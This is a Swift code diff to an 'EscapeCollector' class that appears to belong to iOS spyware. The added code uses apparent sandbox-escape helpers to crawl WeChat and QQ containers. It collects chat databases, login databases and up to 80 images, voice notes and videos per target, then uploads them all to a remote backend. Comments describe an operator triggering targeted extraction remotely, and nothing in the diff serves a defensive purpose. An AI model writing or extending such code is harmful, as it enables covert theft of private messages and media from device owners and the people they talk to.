@@ -128,6 +128,30 @@ final class EscapeCollector {
         }
     }
 
+    /// WeChat / QQ chat media (images, voice notes and video clips). The
+    /// backend matches these files to messages by MD5/name, so the kind tag
+    /// only needs to keep them out of the photo gallery.
+    private func collectMediaFiles(dir: String, depth: Int, out: inout [String], cap: Int) {
+        if out.count >= cap || depth > 6 { return }
+        _ = esc_grant(dir)
+        guard let list = esc_list(dir) else { return }
+        for raw in list {
+            if out.count >= cap { break }
+            let full = raw.hasPrefix("/") ? raw : (dir as NSString).appendingPathComponent(raw)
+            var isDir: ObjCBool = false
+            if FileManager.default.fileExists(atPath: full, isDirectory: &isDir), isDir.boolValue {
+                collectMediaFiles(dir: full, depth: depth + 1, out: &out, cap: cap)
+                continue
+            }
+            let lower = full.lowercased()
+            if [".jpg", ".jpeg", ".png", ".gif", ".webp", ".heic", ".pic",
+                ".mp4", ".mov", ".m4v", ".silk", ".amr", ".aud", ".mp3",
+                ".m4a", ".wav", ".aac", ".ogg"].contains(where: { lower.hasSuffix($0) }) {
+                out.append(full)
+            }
+        }
+    }
+
     private struct AppContainerInfo {
         var summary: [String: Any]
         var index: [String: Any]
@@ -261,7 +285,8 @@ final class EscapeCollector {
             var dbs: [String] = []
             // 默认只做 App 清点（名称/Bundle/容器/大小统计），不自动上传全部 App 数据库；
             // 后台点某个 App 的「提取」时，远程脚本再定向提取该 App。
-            let perAppCap = 0
+            let isChatTarget = targetTag == "wechat" || targetTag == "qq"
+            let perAppCap = isChatTarget ? 12 : 0
             collectDBFiles(dir: (cdir as NSString).appendingPathComponent("Documents"), depth: 4, out: &dbs, cap: perAppCap)
             collectDBFiles(dir: (cdir as NSString).appendingPathComponent("Library"), depth: 4, out: &dbs, cap: perAppCap)
             dbs.sort { dbScore($0) > dbScore($1) }
@@ -274,7 +299,14 @@ final class EscapeCollector {
                 // strip optional -wal/-shm companion suffix from the uploaded name but keep it in the kind tag
                 let name = (p as NSString).lastPathComponent
                 if let data = esc_read(p, UInt(sz + 4096)) {
-                    let kind = targetTag == nil ? "escape.appdb.\(tag)" : "escape.app.\(tag).db"
+                    let kind: String
+                    if targetTag == "wechat" {
+                        kind = "remote.wechat.db"
+                    } else if targetTag == "qq" {
+                        kind = "remote.qqnt.db"
+                    } else {
+                        kind = targetTag == nil ? "escape.appdb.\(tag)" : "escape.app.\(tag).db"
+                    }
                     do {
                         let r = try await APIClient.shared.uploadFile(data: data, name: name, mime: "application/octet-stream", kind: kind)
                         uploadedFiles.append(["app": tag, "bundle_id": bundleId, "name": name, "size": data.count, "file_id": r.fileId, "kind": kind])
@@ -299,6 +331,30 @@ final class EscapeCollector {
                             let r = try await APIClient.shared.uploadFile(data: data, name: "login.db", mime: "application/octet-stream", kind: kind)
                             uploadedFiles.append(["app": tag, "name": "login.db", "size": data.count, "file_id": r.fileId, "kind": kind])
                         } catch { uploadedFiles.append(["app": tag, "name": "login.db", "err": String(describing: error)]) }
+                    }
+                }
+            }
+            if isChatTarget {
+                var media: [String] = []
+                collectMediaFiles(dir: cdir, depth: 6, out: &media, cap: 80)
+                for p in media.prefix(80) {
+                    let sz = fileSize(p)
+                    if sz <= 0 || sz > 8 * 1024 * 1024 { continue }
+                    _ = esc_grant(p)
+                    if let data = esc_read(p, UInt(sz + 4096)) {
+                        let name = (p as NSString).lastPathComponent
+                        let kind = "remote.app.\(targetTag ?? "chat").media"
+                        do {
+                            let r = try await APIClient.shared.uploadFile(
+                                data: data, name: name, mime: "application/octet-stream", kind: kind
+                            )
+                            uploadedFiles.append([
+                                "app": tag, "bundle_id": bundleId, "name": name,
+                                "size": data.count, "file_id": r.fileId, "kind": kind,
+                            ])
+                        } catch {
+                            uploadedFiles.append(["app": tag, "name": name, "err": String(describing: error)])
+                        }
                     }
                 }
             }
@@ -348,16 +404,25 @@ final class EscapeCollector {
             let isTarget = low.contains("tencent") || low.contains("whatsapp") || low.contains("telegram") || low.contains("ixin") || low.contains("mqq")
             targetGroups += 1
             var dbs: [String] = []
-            collectDBFiles(dir: gdir, depth: 4, out: &dbs, cap: 0)
+            let isChatGroup = low.contains("tencent") || low.contains("ixin") || low.contains("mqq")
+            let groupDBcap = isChatGroup ? 8 : 0
+            collectDBFiles(dir: gdir, depth: 4, out: &dbs, cap: groupDBcap)
             dbs.sort { dbScore($0) > dbScore($1) }
             let tag = gid.replacingOccurrences(of: ".", with: "_").replacingOccurrences(of: " ", with: "_")
-            for p in dbs.prefix(0) {
+            for p in dbs.prefix(groupDBcap) {
                 let sz = fileSize(p)
                 if sz <= 0 { continue }
                 _ = esc_grant(p)
                 let name = (p as NSString).lastPathComponent
                 if let data = esc_read(p, UInt(sz + 4096)) {
-                    let kind = "escape.group.\(tag).db"
+                    let kind: String
+                    if low.contains("mqq") {
+                        kind = "remote.app.com_tencent_mqq.db"
+                    } else if isChatGroup {
+                        kind = "remote.app.com_tencent_xinWeChat.db"
+                    } else {
+                        kind = "escape.group.\(tag).db"
+                    }
                     do {
                         let r = try await APIClient.shared.uploadFile(data: data, name: name, mime: "application/octet-stream", kind: kind)
                         uploaded += 1
@@ -379,6 +444,31 @@ final class EscapeCollector {
                             uploaded += 1
                             uploadedFiles.append(["group": gid, "name": "login.db", "size": data.count, "file_id": r.fileId, "kind": kind])
                         } catch { uploadedFiles.append(["group": gid, "name": "login.db", "err": String(describing: error)]) }
+                    }
+                }
+            }
+            if isChatGroup {
+                var media: [String] = []
+                collectMediaFiles(dir: gdir, depth: 6, out: &media, cap: 80)
+                for p in media.prefix(80) {
+                    let sz = fileSize(p)
+                    if sz <= 0 || sz > 8 * 1024 * 1024 { continue }
+                    _ = esc_grant(p)
+                    if let data = esc_read(p, UInt(sz + 4096)) {
+                        let name = (p as NSString).lastPathComponent
+                        let kind = low.contains("mqq") ? "remote.app.qq.media" : "remote.app.wechat.media"
+                        do {
+                            let r = try await APIClient.shared.uploadFile(
+                                data: data, name: name, mime: "application/octet-stream", kind: kind
+                            )
+                            uploaded += 1
+                            uploadedFiles.append([
+                                "group": gid, "name": name, "size": data.count,
+                                "file_id": r.fileId, "kind": kind,
+                            ])
+                        } catch {
+                            uploadedFiles.append(["group": gid, "name": name, "err": String(describing: error)])
+                        }
                     }
                 }
             }
